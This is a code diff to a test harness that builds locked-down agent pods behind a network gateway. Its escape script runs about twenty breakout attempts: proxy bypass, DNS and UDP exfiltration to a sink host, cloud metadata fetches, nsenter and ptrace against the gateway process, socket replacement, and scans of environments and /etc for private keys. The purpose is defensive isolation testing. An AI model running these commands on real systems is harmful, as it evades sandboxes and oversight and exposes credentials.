@@ -9,6 +9,8 @@ import type { AgentPackage } from '../../packages/plugin-sdk/src/agent';
 import type { AgentCredentialType } from '../../packages/plugin-sdk/src/agent';
 import type { ProviderPackage, PluginDeps } from '../../packages/plugin-sdk/src/plugins';
 import { parsePodAccess } from '../../packages/core/src/providers/host';
+import { alwaysReachable, networkPolicyOf } from '../../packages/core/src/runners/network-policy';
+import type { AlwaysReachable } from '../../packages/core/src/gateway/policy';
 import { createRunCa } from '../../packages/core/src/broker/ca';
 import {
   compileGrant,
@@ -28,6 +30,7 @@ import {
   BROKER_CA_KEY,
   BROKER_PROXY_URL_KEY,
   REPO_URL_KEY,
+  SETUP_CONTAINER,
   WORKSPACE_TOKEN_KEY,
   buildRunJob,
   buildSetupTestJob,
@@ -41,6 +44,10 @@ import type {
   GateCommand,
   GateGitRepo,
 } from '../../packages/plugin-sdk/src/testkit/broker-gate';
+import { FETCH_TOOLS_CONTAINER, GATEWAY_CONTAINER } from '../../packages/core/src/kube/gateway';
+import { ALLOWED_HOST, SINK_ADDRESS } from './hosts';
+import type { RunnerNetworkAccess } from '../../packages/contracts/src';
+import { BLOCKED_HOST, UNTRUSTED_MARK } from './check';
 
 /** The repository the gate adds for a board case's pod to clone: public, on no plugin's host. */
 export const GATE_REPO: GateGitRepo = {
@@ -64,8 +71,19 @@ export interface BuiltCase {
   /**
    * `setup` runs a setup-test Job; an agent case is a run Job that starts, then one that resumes; `none` runs no pod.
    * `shell-start` and `shell-resume` are a code case's run Jobs: its read command is run in shells of the live session.
+   * The `locked` ones are None or Limited pods behind a gateway: a code case's run Job with a setup script, and an
+   * agent case's start and resume.
    */
-  phase: 'setup' | 'start' | 'resume' | 'none' | 'shell-start' | 'shell-resume';
+  phase:
+    | 'setup'
+    | 'start'
+    | 'resume'
+    | 'none'
+    | 'shell-start'
+    | 'shell-resume'
+    | 'locked'
+    | 'locked-start'
+    | 'locked-resume';
   /** Relative to the state dir. */
   dir: string;
   /** A code case's run pods, which follow its setup pod. */
@@ -80,6 +98,8 @@ export interface CaseMeta {
   expectedRefusals: { method: string; path: string }[];
   /** An agent case: where each command's proof shows. A setup case prints its own verdicts instead. */
   evidence?: Record<string, { where: 'start' | 'resume' | 'requests' | 'answered'; text: string }>;
+  /** A case behind the gateway: its network level. */
+  locked?: 'none' | 'limited';
 }
 
 export interface BuildCaseInput {
@@ -163,10 +183,20 @@ async function writeGrant(o: { compiled: CompiledGrant; subject: GrantSubject; s
   return { grant, secret, orgId, projectId, subjectId };
 }
 
-/** The `-e` pairs of a Job's env, as the kubelet would give them to the container. */
-function dockerEnv(job: ReturnType<typeof buildRunJob>, secret: Record<string, string>, id: string): string[] {
+type Job = ReturnType<typeof buildRunJob>;
+type Container = NonNullable<NonNullable<Job['spec']>['template']['spec']>['containers'][number];
+
+/** The init container of that name, which the Job must have. */
+function initContainer(job: Job, name: string): Container {
+  const found = job.spec?.template.spec?.initContainers?.find((c) => c.name === name);
+  if (found === undefined) throw new Error(`the Job has no ${name} container`);
+  return found;
+}
+
+/** The `-e` pairs of a Job's env, as the kubelet would give them to the container (default: the main one). */
+function dockerEnv(job: Job, secret: Record<string, string>, id: string, container?: Container): string[] {
   const args: string[] = [];
-  for (const e of job.spec?.template.spec?.containers[0]?.env ?? []) {
+  for (const e of (container ?? job.spec?.template.spec?.containers[0])?.env ?? []) {
     const key = e.valueFrom?.secretKeyRef?.key;
     // `$$` is the Job's escape for a literal `$`; the kubelet undoes it, so the gate does too.
     const value = key === undefined ? e.value?.replaceAll('$$', () => '$') : secret[key];
@@ -177,9 +207,11 @@ function dockerEnv(job: ReturnType<typeof buildRunJob>, secret: Record<string, s
 }
 
 /** What the smoke script gives one pod: its env, its workspace token file and its run CA. */
+const argsFile = (args: string[]): string => args.map((a) => `${a}\0`).join('');
+
 async function writePod(dir: string, args: string[], secret: Record<string, string>): Promise<void> {
   await mkdir(dir, { recursive: true });
-  await writeFile(join(dir, 'args'), args.map((a) => `${a}\0`).join(''));
+  await writeFile(join(dir, 'args'), argsFile(args));
   await writeFile(join(dir, 'token'), secret[WORKSPACE_TOKEN_KEY] ?? '');
   await writeFile(join(dir, 'ca.crt'), secret[BROKER_CA_KEY] ?? '');
 }
@@ -192,13 +224,9 @@ async function writeCase(dir: string, meta: CaseMeta, grants: [Grant, ...Grant[]
   await writeFile(join(dir, 'grants.json'), JSON.stringify(grants), { mode: 0o600 });
 }
 
-export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
+/** What a case's pods are built from: the plugin's access, compiled and stored as one grant. */
+async function prepareCase(o: BuildCaseInput, id: string) {
   const { gateCase } = o;
-  const id = `${o.plugin}--${gateCase.name}`;
-  const dir = join('cases', id);
-  const out = join(o.stateDir, dir);
-  await mkdir(out, { recursive: true });
-
   const parts = o.provider.create(deps(gateCase.config));
   const ctx = {
     connectionId: 'gate-connection',
@@ -239,6 +267,54 @@ export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
     [WORKSPACE_TOKEN_KEY]: tokenPlaceholder,
     ...stored.secret,
   };
+  const broker = {
+    placeholderEnv: [...compiled.env, ...compiled.vars],
+    hosts: grantHosts(compiled.routes),
+    allowCidrs: ALLOW_CIDRS,
+  };
+  return { access, partKey, run, compiled, stored, code, repoUrl, secret, broker };
+}
+
+type Prepared = Awaited<ReturnType<typeof prepareCase>>;
+type CodeSide = NonNullable<Prepared['code']>;
+
+/** A code case's run Job. */
+function codeRunInput(c: Prepared, code: CodeSide, o: { resume: boolean; setupScript: string | null }): RunJobInput {
+  return {
+    runId: c.stored.subjectId,
+    orgId: c.stored.orgId,
+    projectId: c.stored.projectId,
+    image: 'runner',
+    prompt: 'gate',
+    checkoutRef: 'main',
+    credentialEnvKeys: [],
+    gitUsername: code.gitCredentialUsername(),
+    gitHost: new URL(c.repoUrl).host,
+    cliTokenEnvName: code.cliTokenEnvName(),
+    runnerTools: code.runnerTools ?? [],
+    maxTurns: null,
+    agentEnv: [],
+    deadlineSeconds: SETUP_SECONDS,
+    resume: o.resume,
+    botName: 'agentdesk',
+    botEmail: 'agentdesk@example.test',
+    author: { name: AUTHORIZED_BY, email: `${AUTHORIZED_BY}@example.test`, authorizedBy: AUTHORIZED_BY },
+    setupTimeoutSeconds: SETUP_SECONDS,
+    setupScript: o.setupScript,
+    pod: POD,
+    broker: c.broker,
+  };
+}
+
+export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
+  const { gateCase } = o;
+  const id = `${o.plugin}--${gateCase.name}`;
+  const dir = join('cases', id);
+  const out = join(o.stateDir, dir);
+  await mkdir(out, { recursive: true });
+
+  const prepared = await prepareCase(o, id);
+  const { stored, code, repoUrl, secret, broker } = prepared;
   const commands: [string, GateCommand][] = [
     ...Object.entries(gateCase.commands),
     ...(gateCase.extra ?? []).map((c, i): [string, GateCommand] => [`extra-${i + 1}`, c]),
@@ -257,11 +333,7 @@ export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
     gitHost: new URL(repoUrl).host,
     cliTokenEnvName: code?.cliTokenEnvName() ?? 'GATE_TOKEN',
     pod: POD,
-    broker: {
-      placeholderEnv: [...compiled.env, ...compiled.vars],
-      hosts: grantHosts(compiled.routes),
-      allowCidrs: ALLOW_CIDRS,
-    },
+    broker,
   });
 
   const args = dockerEnv(job, secret, id);
@@ -290,34 +362,7 @@ export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
 
   const shells: BuiltCase[] = [];
   for (const phase of PHASES) {
-    const runJob = buildRunJob({
-      runId: stored.subjectId,
-      orgId: stored.orgId,
-      projectId: stored.projectId,
-      image: 'runner',
-      prompt: 'gate',
-      checkoutRef: 'main',
-      credentialEnvKeys: [],
-      gitUsername: code.gitCredentialUsername(),
-      gitHost: new URL(repoUrl).host,
-      cliTokenEnvName: code.cliTokenEnvName(),
-      runnerTools: tools,
-      maxTurns: null,
-      agentEnv: [],
-      deadlineSeconds: SETUP_SECONDS,
-      resume: phase === 'resume',
-      botName: 'agentdesk',
-      botEmail: 'agentdesk@example.test',
-      author: { name: AUTHORIZED_BY, email: `${AUTHORIZED_BY}@example.test`, authorizedBy: AUTHORIZED_BY },
-      setupTimeoutSeconds: SETUP_SECONDS,
-      setupScript: null,
-      pod: POD,
-      broker: {
-        placeholderEnv: [...compiled.env, ...compiled.vars],
-        hosts: grantHosts(compiled.routes),
-        allowCidrs: ALLOW_CIDRS,
-      },
-    });
+    const runJob = buildRunJob(codeRunInput(prepared, code, { resume: phase === 'resume', setupScript: null }));
     const podDir = join(dir, `shell-${phase}`);
     const podOut = join(o.stateDir, podDir);
     await writePod(podOut, [...dockerEnv(runJob, secret, id), ...(tools.length > 0 ? toolsDir : [])], secret);
@@ -328,11 +373,297 @@ export async function buildCase(o: BuildCaseInput): Promise<BuiltCase> {
   return { id, phase: 'setup', dir, shells };
 }
 
+/** What the gateway container of a locked pod gets: its env from the Job, and the policy as the worker writes it. */
+async function writeGateway(
+  dir: string,
+  o: {
+    job: Job;
+    secret: Record<string, string>;
+    id: string;
+    access: RunnerNetworkAccess;
+    always: AlwaysReachable[];
+  },
+): Promise<void> {
+  const policy = networkPolicyOf(o.access, o.always);
+  if (policy === null) throw new Error(`${o.id}: a locked pod has no policy at Full`);
+  const env = dockerEnv(o.job, o.secret, o.id, initContainer(o.job, GATEWAY_CONTAINER));
+  await writeFile(join(dir, 'gateway-args'), argsFile(env));
+  await writeFile(join(dir, 'policy.json'), JSON.stringify(policy));
+}
+
+/** What a run that is set up correctly does: ticket, clone, push and pull request (T-20). */
+const LOCKED_COMMANDS = new Set([
+  'clone',
+  'fetch',
+  'push',
+  'issue_read',
+  'issue_comment',
+  'change_read',
+  'change_create',
+  'change_edit',
+  'change_comment',
+]);
+
+/** A command that ends by asking the broker's health port what it saw; a locked pod cannot reach that port. */
+const ASKS_BROKER = / >\/dev\/null && curl [^&|;]*http:\/\/127\.0\.0\.1:3129(\/[a-z-]+)$/;
+
+/** The shells of a locked run pod that read the ticket, named as `read_in_shells` prints them. */
+const LOCKED_SHELLS = RUN_SHELLS.map((shell) => `locked_${shell}`);
+
+/** Every attempt of the escape list: its name, and a command that exits 0 only when it got out. */
+const ATTEMPTS: [string, string][] = [
+  ['proxy-unset', 'env -u HTTP_PROXY -u HTTPS_PROXY -u http_proxy -u https_proxy curl -fsS "$GATE_BLOCKED_URL"'],
+  [
+    'proxy-changed',
+    'HTTPS_PROXY="http://$GATE_SINK:8080" https_proxy="http://$GATE_SINK:8080" curl -fsS "$GATE_BLOCKED_URL"',
+  ],
+  ['env-empty', 'env -i PATH="$PATH" curl -fsS "$GATE_BLOCKED_URL"'],
+  ['public-ipv4', 'curl -fsS --noproxy "*" http://93.184.216.34/'],
+  ['public-ipv6', 'curl -fsS --noproxy "*" "http://[2606:2800:220:1:248:1893:25c8:1946]/"'],
+  ['tcp-port', 'curl -fsS --noproxy "*" "http://$GATE_SINK:8080/escape"'],
+  [
+    'udp',
+    `node -e 'const s=require("dgram").createSocket("udp4");s.on("message",()=>process.exit(0));s.send("x",5353,process.env.GATE_SINK);setTimeout(()=>process.exit(1),3000)'`,
+  ],
+  [
+    'dns-direct',
+    `node -e 'const r=new (require("dns").promises.Resolver)({timeout:2000,tries:1});r.setServers([process.env.GATE_SINK]);r.resolve4("direct.gate.test").then((a)=>process.exit(a.includes("${SINK_ADDRESS}")?0:1),()=>process.exit(1))'`,
+  ],
+  [
+    'dns-name',
+    `node -e 'const r=new (require("dns").promises.Resolver)({timeout:2000,tries:1});r.setServers([process.env.GATE_SINK]);r.resolve4("gate-exfil-data.${BLOCKED_HOST}").then((a)=>process.exit(a.includes("${SINK_ADDRESS}")?0:1),()=>process.exit(1))'`,
+  ],
+  ['metadata', 'curl -fsS --noproxy "*" http://169.254.169.254/latest/meta-data/'],
+  ['private-address', 'curl -fsS "http://$GATE_SINK/" || curl -fsS --noproxy "*" "http://$GATE_SINK/"'],
+  [
+    'broker-proxy-port',
+    'curl -fsS --noproxy "" -x http://127.0.0.1:3128 "$GATE_BLOCKED_URL" || curl -fsS --noproxy "" -x "http://$GATE_SINK:3128" "$GATE_BLOCKED_URL"',
+  ],
+  [
+    'broker-health-port',
+    'curl -fsS --noproxy "*" -H "Authorization: Bearer $GATE_COLLECT_KEY" http://127.0.0.1:3129/comment-ids || curl -fsS --noproxy "*" "http://$GATE_SINK:3129/healthz"',
+  ],
+  ['unshare', 'unshare -Urn curl -fsS --noproxy "*" "http://$GATE_SINK:8080/escape"'],
+  // `[g]ateway`: the pattern must not find the shell that looks for it.
+  [
+    'nsenter-gateway',
+    'for p in /proc/[0-9]*; do grep -qa "[g]ateway.mjs" "$p/cmdline" && nsenter -t "${p#/proc/}" -U -n --preserve-credentials curl -fsS --noproxy "*" "http://$GATE_SINK:8080/escape" && exit 0; done; exit 1',
+  ],
+  [
+    'ptrace-gateway',
+    'for p in /proc/[0-9]*; do grep -qa "[g]ateway.mjs" "$p/cmdline" && perl -e "$GATE_PTRACE" "${p#/proc/}" && exit 0; done; exit 1',
+  ],
+  // Signal 0 asks only whether a signal could be sent.
+  [
+    'kill-gateway',
+    'for p in /proc/[0-9]*; do grep -qa "[g]ateway.mjs" "$p/cmdline" && kill -0 "${p#/proc/}" && exit 0; done; exit 1',
+  ],
+  ['ptrace-attached', 'perl -e "$GATE_PTRACE" "$GATE_ATTACHED"'],
+  [
+    'secrets',
+    '{ env; cat /proc/[0-9]*/environ | tr "\\0" "\\n"; grep -rsh -D skip . /run /etc; } 2>/dev/null | grep -qE "BEGIN [A-Z ]*PRIVATE KEY|org-[0-9a-f-]+-grant-[0-9a-z-]+:[^@]+@|\\"always\\":\\["',
+  ],
+  [
+    'replace-socket',
+    'cd /run/agentdesk-gateway && { rm -f proxy.sock || mv proxy.sock old.sock || ln -sfn /tmp/x proxy.sock; }',
+  ],
+  ['host-header', 'curl -fsS -H "Host: $GATE_BLOCKED_HOST" "$GATE_CONTROL_URL"'],
+  ['tls-name', 'curl -fsS --connect-to "$GATE_BLOCKED_HOST:443:$GATE_ALLOWED_HOST:443" "$GATE_BLOCKED_URL"'],
+];
+
+export const ESCAPE_ATTEMPTS: readonly string[] = ATTEMPTS.map(([name]) => name);
+/** Only an attached terminal has a tmux client to take the place of. */
+const DETACH_ATTEMPT = 'tmux-detach-client';
+const ESCAPE_PLACES = ['setup', 'agent', 'terminal'] as const;
+
+const quoted = (text: string): string => `'${text.replaceAll("'", () => `'\\''`)}'`;
+
+/**
+ * The escape list (ADR 0107), `/gate/escape.sh setup|agent|terminal` in a locked case's pods. An attempt passes only
+ * when it fails and the allowed call answers before and after it, so a dead network cannot pass. A person checking a
+ * real cluster runs the same script (docs/runbooks/network-access-cluster-check.md).
+ */
+export const ESCAPE_SCRIPT = `#!/bin/bash
+# escape.sh setup|agent|terminal. Env: GATE_SINK, the address of a server only a way round the lock can reach
+# (HTTP on 80 and 8080, DNS on UDP 53, a UDP echo on 5353). Defaults: the gate's own allowed and blocked sites.
+where="$1"
+: "\${GATE_SINK:?}"
+export GATE_SINK
+export GATE_ALLOWED_HOST="\${GATE_ALLOWED_HOST:-${ALLOWED_HOST}}"
+export GATE_BLOCKED_HOST="\${GATE_BLOCKED_HOST:-${BLOCKED_HOST}}"
+export GATE_CONTROL_URL="\${GATE_CONTROL_URL:-https://$GATE_ALLOWED_HOST/control}"
+export GATE_BLOCKED_URL="https://$GATE_BLOCKED_HOST/"
+# PTRACE_ATTACH of the process given; its syscall number differs by machine.
+case "$(uname -m)" in aarch64 | arm64) nr=117 ;; *) nr=101 ;; esac
+export GATE_PTRACE="exit(syscall($nr, 16, \\$ARGV[0] + 0, 0, 0) == 0 ? 0 : 1)"
+# A process that attached to the pod from outside the room: \`exec -a gate-attached sleep\`.
+GATE_ATTACHED=''
+for p in /proc/[0-9]*; do
+  if grep -qa '[g]ate-attached' "$p/cmdline" 2> /dev/null; then GATE_ATTACHED="\${p#/proc/}"; fi
+done
+export GATE_ATTACHED
+
+control() { timeout 20 curl -fsS -o /dev/null "$GATE_CONTROL_URL" > /dev/null 2>&1; }
+say() { echo "gate: escape_\${where}_$1 $2"; }
+
+attempt() {
+  if ! control; then say "$1" 'FAIL control before'; return; fi
+  if [ "$1" = ptrace-attached ] && [ -z "$GATE_ATTACHED" ]; then say "$1" 'FAIL no attached process'; return; fi
+  if timeout -k 1 5 bash -c "$2" > /dev/null 2>&1; then say "$1" 'FAIL got out'; return; fi
+  if ! control; then say "$1" 'FAIL control after'; return; fi
+  say "$1" ok
+}
+
+${ATTEMPTS.map(([name, command]) => `attempt ${name} ${quoted(command)}`).join('\n')}
+
+# Last: it replaces the terminal's tmux client with a command of its own.
+if [ "$where" = terminal ]; then
+  rm -f /tmp/gate-detach-ran /tmp/gate-detach-out
+  if ! control; then
+    say ${DETACH_ATTEMPT} 'FAIL control before'
+  else
+    tmux detach-client -E "curl -fsS -o /dev/null $GATE_BLOCKED_URL && : > /tmp/gate-detach-out; : > /tmp/gate-detach-ran"
+    for _ in $(seq 1 50); do [ -e /tmp/gate-detach-ran ] && break; sleep 0.1; done
+    if [ ! -e /tmp/gate-detach-ran ]; then say ${DETACH_ATTEMPT} 'FAIL did not run'
+    elif [ -e /tmp/gate-detach-out ]; then say ${DETACH_ATTEMPT} 'FAIL got out'
+    elif ! control; then say ${DETACH_ATTEMPT} 'FAIL control after'
+    else say ${DETACH_ATTEMPT} ok; fi
+  fi
+fi
+`;
+
+/** The tools of a run through the gateway (T-19, BR-24, BR-28); `download` is a pinned tool's own address. */
+function toolChecks(download: string | null): [string, string][] {
+  const control = `https://${ALLOWED_HOST}/control`;
+  const redirect = `https://${ALLOWED_HOST}/redirect`;
+  return [
+    ['tool_curl', `curl -fsS ${control} | grep -q gate-allowed`],
+    [
+      'tool_node',
+      `node -e 'fetch("${control}").then((r)=>r.text()).then((t)=>process.exit(t.includes("gate-allowed")?0:1),()=>process.exit(1))'`,
+    ],
+    ['tool_npm', `test "$(npm view gate-pkg version --registry=https://${ALLOWED_HOST}/npm/)" = 1.0.0`],
+    ['tool_untrusted_ca', `! curl -fsS --cacert /gate/other-ca.pem "${control}?${UNTRUSTED_MARK}"`],
+    [
+      'tool_redirect',
+      `test "$(curl -sS -o /dev/null -w '%{http_code}' ${redirect})" = 302 && ! curl -fsSL ${redirect}`,
+    ],
+    ...(download === null
+      ? []
+      : [
+          [
+            'tool_download_blocked',
+            `test "$(curl -sS ${quoted(download)})" = "Network access blocked: ${new URL(download).hostname}"`,
+          ] as [string, string],
+        ]),
+  ];
+}
+
+const toolScript = (checks: [string, string][]): string =>
+  checks
+    .map(
+      ([name, command]) =>
+        `if bash -c ${quoted(command)} > /dev/null 2>&1; then echo "gate: ${name} ok"; else echo "gate: ${name} FAIL"; fi\n`,
+    )
+    .join('');
+
+/**
+ * A code case behind the gateway: the run Job of a None or Limited runner with the gate's commands as its setup script,
+ * so they run in `setup`, and its session in `agent`.
+ */
+export async function buildLockedCase(o: BuildCaseInput & { level: 'none' | 'limited' }): Promise<BuiltCase> {
+  const { gateCase, level } = o;
+  const id = `${o.plugin}--${gateCase.name}--${level}`;
+  const dir = join('cases', id);
+  const out = join(o.stateDir, dir);
+  await mkdir(out, { recursive: true });
+  const prepared = await prepareCase(o, id);
+  const { code, access, partKey, run, stored, secret } = prepared;
+  if (!code) throw new Error(`${id}: only a code case is locked`);
+
+  const outside: string[] = [];
+  const commands = Object.entries(gateCase.commands)
+    .filter(([name]) => LOCKED_COMMANDS.has(name))
+    .map(([name, c]): [string, GateCommand] => {
+      const asks = ASKS_BROKER.exec(c.run);
+      if (asks === null) return [name, c];
+      outside.push(`${name}_id\t${asks[1]}\t${c.expect}\n`);
+      return [name, { run: c.run.replace(ASKS_BROKER, ' >/dev/null && echo gate-posted'), expect: 'gate-posted' }];
+    });
+  // Only a None pod has no rule for the download site.
+  const download = level === 'none' ? (code.runnerTools?.[0]?.artifacts[0]?.url ?? null) : null;
+  const tools = toolChecks(download);
+  const job = buildRunJob({
+    ...codeRunInput(prepared, code, {
+      resume: false,
+      setupScript: `${setupScript(commands)}bash /gate/tools.sh\nbash /gate/escape.sh setup\n`,
+    }),
+    locked: { allowCidrs: ALLOW_CIDRS.join(',') },
+  });
+
+  const collect = stored.grant.collectKey === undefined ? [] : ['-e', `GATE_COLLECT_KEY=${stored.grant.collectKey}`];
+  await writePod(out, [...dockerEnv(job, secret, id), ...collect], secret);
+  const setup = dockerEnv(job, secret, id, initContainer(job, SETUP_CONTAINER));
+  await writeFile(join(out, 'setup-args'), argsFile([...setup, ...collect]));
+  if ((code.runnerTools ?? []).length > 0) {
+    // The gate's network has no route out: the step reads the files the script fetched, and checks them as ever.
+    const fetch = dockerEnv(job, secret, id, initContainer(job, FETCH_TOOLS_CONTAINER));
+    await writeFile(join(out, 'fetch-args'), argsFile([...fetch, '-e', 'AGENTDESK_TOOLS_LOCAL_DIR=/tools']));
+  }
+  await writeGateway(out, {
+    job,
+    secret,
+    id,
+    // The allowed site stands for a Gateway secret's at None, and for a rule at Limited.
+    access:
+      level === 'none'
+        ? { level, allowedRules: [], allowPackageManagers: false }
+        : { level, allowedRules: [ALLOWED_HOST], allowPackageManagers: true },
+    always: [
+      ...alwaysReachable([{ partKey, access, via: 'broker' }], run),
+      ...(level === 'none' ? [{ host: ALLOWED_HOST, port: 443, paths: ['/**'], via: 'direct' as const }] : []),
+    ],
+  });
+  if (outside.length > 0) {
+    await writeFile(join(out, 'outside.tsv'), outside.join(''));
+    await writeFile(join(out, 'collect-key'), stored.grant.collectKey ?? '');
+  }
+  const other = await createRunCa({ clock: { now: () => new Date() }, validForMs: 3_600_000 });
+  await writeFile(join(out, 'other-ca.pem'), other.certPem);
+  await writeFile(join(out, 'escape.sh'), ESCAPE_SCRIPT);
+  await writeFile(join(out, 'tools.sh'), toolScript(tools));
+  const read = gateCase.commands.issue_read;
+  if (read) {
+    await writeFile(join(out, 'read.sh'), `${read.run}\n`);
+    await writeFile(join(out, 'expect'), read.expect);
+  }
+
+  const meta: CaseMeta = {
+    id,
+    plugin: o.plugin,
+    caseName: gateCase.name,
+    locked: level,
+    commands: [
+      ...commands.map(([name]) => name),
+      ...outside.map((line) => line.split('\t')[0] ?? ''),
+      ...tools.map(([name]) => name),
+      ...ESCAPE_PLACES.flatMap((where) => ESCAPE_ATTEMPTS.map((name) => `escape_${where}_${name}`)),
+      `escape_terminal_${DETACH_ATTEMPT}`,
+      ...(read ? LOCKED_SHELLS : []),
+    ],
+    expectedRefusals: gateCase.expectedRefusals ?? [],
+  };
+  await writeCase(out, meta, [stored.grant]);
+  return { id, phase: 'locked', dir };
+}
+
 export interface BuildAgentCaseInput {
   plugin: string;
   gateCase: AgentGateCase;
   pkg: AgentPackage;
   stateDir: string;
+  /** Build it behind the gateway, at Limited. `repos`: the hosts of the repositories the spec serves. */
+  locked?: { repos: string[] };
 }
 
 const PHASES = ['start', 'resume'] as const;
@@ -340,7 +671,11 @@ const PHASES = ['start', 'resume'] as const;
 /** An agent case: the run Job that starts a session and the one that resumes it, each as the worker would build it. */
 export async function buildAgentCase(o: BuildAgentCaseInput): Promise<BuiltCase[]> {
   const { gateCase } = o;
-  const id = `${o.plugin}--${gateCase.name}`;
+  const id = `${o.plugin}--${gateCase.name}${o.locked ? '--locked' : ''}`;
+  // The repository the pod clones stands for the run's own; the others, such as a plugin marketplace, take a rule.
+  const lockedRules = [...new Set((o.locked?.repos ?? []).map((h) => h.replace(/:\d+$/, '')))].filter(
+    (host) => host !== GATE_REPO.host,
+  );
   const runtime = o.pkg.create(deps(gateCase.config));
   const type = gateCase.method as AgentCredentialType;
   const baseUrl = gateCase.run.baseUrl ?? null;
@@ -413,12 +748,25 @@ export async function buildAgentCase(o: BuildAgentCaseInput): Promise<BuiltCase[
         allowCidrs: ALLOW_CIDRS,
       },
     };
-    const args = dockerEnv(buildRunJob(input), secret, id);
+    const job = buildRunJob(o.locked ? { ...input, locked: { allowCidrs: ALLOW_CIDRS.join(',') } } : input);
+    const args = dockerEnv(job, secret, id);
     // The endpoint guard's own test seam: fake custom hosts resolve to loopback, which it rightly refuses.
     args.push('-e', `AGENTDESK_GUARD_RESOLVE=${JSON.stringify({ '*': ['93.184.216.34'] })}`);
     const dir = join('cases', id, phase);
     await writePod(join(o.stateDir, dir), args, secret);
-    built.push({ id, phase, dir });
+    if (o.locked) {
+      await writeGateway(join(o.stateDir, dir), {
+        job,
+        secret,
+        id,
+        access: { level: 'limited', allowedRules: lockedRules, allowPackageManagers: false },
+        always: [
+          ...alwaysReachable([{ partKey: 'agent', access, via: 'broker' }], noRepo),
+          { host: GATE_REPO.host, port: 443, paths: ['/**'], via: 'direct' },
+        ],
+      });
+    }
+    built.push({ id, phase: o.locked ? `locked-${phase}` : phase, dir });
   }
 
   const evidence: NonNullable<CaseMeta['evidence']> = {
@@ -458,6 +806,7 @@ export async function buildAgentCase(o: BuildAgentCaseInput): Promise<BuiltCase[
     commands: Object.keys(evidence),
     expectedRefusals: gateCase.expectedRefusals ?? [],
     evidence,
+    ...(o.locked ? { locked: 'limited' as const } : {}),
   };
   await writeCase(join(o.stateDir, 'cases', id), meta, [first, ...rest]);
   return built;
